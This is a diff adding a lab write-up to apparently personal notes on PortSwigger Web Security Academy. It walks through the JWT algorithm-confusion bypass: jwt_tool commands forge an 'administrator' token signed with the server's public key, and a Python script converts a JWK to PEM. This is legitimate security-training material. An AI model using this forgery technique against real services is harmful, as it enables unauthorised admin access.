@@ -155,5 +155,73 @@ You can log in to your own account using the following credentials: `wiener:pete
 
 </details>
 
+<details>
+<summary>
+
+### Expert [lab](https://portswigger.net/web-security/jwt/algorithm-confusion/lab-jwt-authentication-bypass-via-algorithm-confusion):<br>JWT authentication bypass via algorithm confusion
+
+</summary>
+
+This lab uses a JWT-based mechanism for handling sessions. It uses a robust RSA key pair to sign and verify tokens. However, due to implementation flaws, this mechanism is vulnerable to algorithm confusion attacks.<br>
+To solve the lab, first obtain the server's public key. This is exposed via a standard endpoint. Use this key to sign a modified session token that gives you access to the admin panel at `/admin`, then delete the user `carlos`.<br>
+You can log in to your own account using the following credentials: `wiener:peter`
+
+- Solution
+
+    1. Log in as `wiener:peter`.
+    2. Notice in the requests the cookie is a JWT token.
+    3. Try accessing `/admin`, export (**`x4`**) the request.
+    4. Run `jwt_tool`.
+        ```sh
+        jwt_tool.py -r request.txt
+        ```
+        Observe the decoded token values.
+    5. Check, endpoint `/jkws.json` exist. It can be through discovery.
+    6. Copy the key into this python script
+        ```python
+        import json
+        from base64 import urlsafe_b64decode
+        from cryptography.hazmat.primitives.asymmetric import rsa
+        from cryptography.hazmat.primitives import serialization
+
+        # The (example) JWK as a Python dictionary
+        jwk = {
+            "kty": "RSA",
+            "e": "AQAB",
+            "use": "sig",
+            "kid": "ef2c48bd-a5b6-44ad-8b60-d2bb9122c63b",
+            "alg": "RS256",
+            "n": "qxloGb-h6NW7L_LYobar3OgQPf1-VjC2Bt-CdErDLKH5Jo0pJLtVfrwBRNzIdeRb7nnPatb4j0fOxmEept-CV6ihajcoRXNNabwSX7HkGAgTNFYebjnEzkv8Cr3lJVneVQTE5AYI85wo4q8ySjFeA-E0I3rE5gdPLzdra__TnMSgmEbwt3Ib3eFmR-bBSlKq3dGny-KC1vvrNykjloPBTMGv5O5AORJGaplRdV-ojpzMZGvYN-no1LN4cx4mj8kzXOvMcwhpM1XEqLnkRxfjCAVuiZmDNVcBqafrlQf4iEYY0LapR3aTMNzNH_0Vd-huIrXl_5kih4vS4xXhS60gZQ"
+        }
+
+        # Decode the modulus and exponent
+        n = int.from_bytes(urlsafe_b64decode(jwk['n'] + '=='), byteorder='big')
+        e = int.from_bytes(urlsafe_b64decode(jwk['e'] + '=='), byteorder='big')
+
+        # Create the public key
+        public_key = rsa.RSAPublicNumbers(e, n).public_key()
+
+        # Serialize the public key to PEM format
+        pem = public_key.public_bytes(
+            encoding=serialization.Encoding.PEM,
+            format=serialization.PublicFormat.SubjectPublicKeyInfo
+        )
+
+        # Write the PEM to a file
+        with open('public.pem', 'wb') as f:
+            f.write(pem)
+
+        print("Public key has been saved to 'public.pem'")
+            ```
+    7. Run `jwt_tool`
+        ```sh
+        jwt_tool.py -r request.txt -I -pc sub -pv administrator -X k -pk public.pem -v
+        ```
+    8. Go back to mitmproxy, observer the request that was sent using jwt_tool. Copy the cookie value and paste it to browser.
+    9. Access `/admin` panel and delete Carlilto.
+
+
+    </details>
+
 > [!NOTE]
 > *[JWT uses Base64url, which is slightly different from Base64.](https://stackoverflow.com/questions/58341833/why-base64-is-used-in-jwts#answer-58344036)*
